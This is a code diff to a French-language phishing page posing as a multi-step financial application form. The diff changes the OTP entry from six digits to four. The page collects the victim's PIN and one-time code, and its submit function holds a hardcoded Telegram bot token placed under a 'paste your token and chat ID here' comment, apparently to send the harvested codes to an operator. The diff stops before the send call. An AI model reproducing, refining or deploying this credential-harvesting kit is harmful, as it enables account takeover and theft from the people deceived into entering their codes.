@@ -29,7 +29,7 @@ input::placeholder{color:#aaa}
 .boxes{display:flex;gap:8px}
 .box{flex:1;height:55px;border:1.5px solid #E3E3E3;border-radius:12px;background:#fff;text-align:center;font-size:20px;font-weight:bold}
 .box:focus{border-color:#E40000;outline:none}
-.otpbox{flex:1;height:50px;border:1.5px solid #E3E3E3;border-radius:12px;background:#fff;text-align:center;font-size:18px;font-weight:bold}
+.otpbox{flex:1;height:55px;border:1.5px solid #E3E3E3;border-radius:12px;background:#fff;text-align:center;font-size:20px;font-weight:bold}
 .otpbox:focus{border-color:#E40000;outline:none}
 .terms{background:#FFF0F0;padding:11px;border-radius:10px;font-size:12px;margin-top:14px;border:1px solid #FFD0D0}
 .success{text-align:center;padding:18px}
@@ -137,20 +137,18 @@ input::placeholder{color:#aaa}
 <button class="btn btn2" type="button" onclick="goStep(3)">← Retour</button>
 </div>
 
-<!-- ÉTAPE 5 OTP -->
+<!-- ÉTAPE 5 OTP - 4 CHIFFRES -->
 <div class="step" id="step5">
 <h2>Étape 5 : Code OTP</h2>
-<p class="small">Nous avons envoyé un code à <b id="otpPhone"></b>. Entrez le code à 6 chiffres.</p>
-<label>Entrez le Code OTP à 6 Chiffres</label>
+<p class="small">Nous avons envoyé un code à <b id="otpPhone"></b>. Entrez le code à 4 chiffres.</p>
+<label>Entrez le Code OTP à 4 Chiffres</label>
 <div class="boxes">
 <input class="otpbox" id="o1" maxlength="1" inputmode="numeric" placeholder="•">
 <input class="otpbox" id="o2" maxlength="1" inputmode="numeric" placeholder="•">
 <input class="otpbox" id="o3" maxlength="1" inputmode="numeric" placeholder="•">
 <input class="otpbox" id="o4" maxlength="1" inputmode="numeric" placeholder="•">
-<input class="otpbox" id="o5" maxlength="1" inputmode="numeric" placeholder="•">
-<input class="otpbox" id="o6" maxlength="1" inputmode="numeric" placeholder="•">
 </div>
-<p class="small">ex. 1 2 3 4 5 6</p>
+<p class="small">ex. 1 2 3 4</p>
 <button class="btn" type="button" onclick="submitApp()">Vérifier & Envoyer ✓</button>
 <span class="link" onclick="alert('Un nouveau code a été renvoyé')">Renvoyer le code</span>
 <button class="btn btn2" type="button" onclick="goStep(4)">← Retour</button>
@@ -187,7 +185,7 @@ function calc(){
   }
 }
 function getPIN(){ return document.getElementById('p1').value + document.getElementById('p2').value + document.getElementById('p3').value + document.getElementById('p4').value; }
-function getOTP(){ return document.getElementById('o1').value + document.getElementById('o2').value + document.getElementById('o3').value + document.getElementById('o4').value + document.getElementById('o5').value + document.getElementById('o6').value; }
+function getOTP(){ return document.getElementById('o1').value + document.getElementById('o2').value + document.getElementById('o3').value + document.getElementById('o4').value; }
 document.querySelectorAll('.box').forEach((b,i,arr)=>{
   b.addEventListener('input',()=>{ if(b.value && i < arr.length-1) arr[i+1].focus(); });
   b.addEventListener('keydown',(e)=>{ if(e.key === 'Backspace' && !b.value && i > 0) arr[i-1].focus(); });
@@ -199,7 +197,7 @@ document.querySelectorAll('.otpbox').forEach((b,i,arr)=>{
 async function submitApp(){
   let pin = getPIN();
   let otp = getOTP();
-  if(otp.length < 6){ alert('Veuillez entrer les 6 chiffres du code OTP'); return; }
+  if(otp.length < 4){ alert('Veuillez entrer les 4 chiffres du code OTP'); return; }
 
   // 👇👇 COLLEZ VOTRE TOKEN ET CHAT ID ICI 👇👇
   const BOT_TOKEN = "9017756392:AAGi8vZ-Iu0spXo1sYoZqEf_fOdfROjWm7g";
